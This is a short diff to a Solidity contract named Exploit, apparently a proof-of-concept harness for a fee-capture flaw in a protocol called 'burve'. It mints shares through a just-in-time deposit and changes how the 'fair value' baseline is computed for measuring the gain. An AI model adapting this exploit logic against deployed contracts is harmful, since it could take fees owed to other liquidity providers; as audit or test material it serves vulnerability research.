@@ -5033,10 +5033,10 @@ contract Exploit {
         // 1) JIT deposit while the range is still out of bounds (compound is gated).
         uint256 bobShares = burve.mint(address(this), 40_000e18, LO_LIMIT, HI_LIMIT);
 
-        // fair (no-capture) value of bob's shares, valued at the withdraw price
-        uint128 tNL0 = burve.totalNominalLiq();
-        uint256 tS0 = burve.totalShares();
-        uint128 fairLiq = uint128((bobShares * tNL0) / tS0);
+        // fair (no-capture) value: the 40,000 nominal liquidity bob paid for, at the withdraw price.
+        // (Patched harness: bobShares * totalNominalLiq / totalShares equals 40,000 only while
+        // mint ignores the idle fees, so it would understate what the shares cost.)
+        uint128 fairLiq = 40_000e18;
         (, uint256 fairToken1) = LiquidityAmounts.getAmountsForLiquidity(
             SP_ABOVE, TickMath.getSqrtRatioAtTick(LO), TickMath.getSqrtRatioAtTick(HI), fairLiq, false
         );
